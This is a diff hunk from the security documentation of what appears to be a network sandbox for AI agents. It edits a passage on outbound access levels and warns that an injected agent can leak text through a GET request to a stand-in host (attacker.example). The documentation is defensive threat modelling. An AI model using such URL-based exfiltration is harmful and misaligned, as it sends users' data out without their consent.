@@ -52,7 +52,7 @@ the agent sends with your own credentials reaches your account, and every
 `--allow` host and every host in the allow file gets whatever the agent
 sends, masked. Allow narrow, and only for the task. Level 0
 (`--open-network`) and `--login` runs have full outbound network access,
-your network included. The PowerShell wrapper has no network levels yet.
+your network included.
 
 **Reads can carry data.** The web is read-only, but a `GET` still sends its
 URL. An injected agent can fetch `https://attacker.example/?q=<text>`, and the
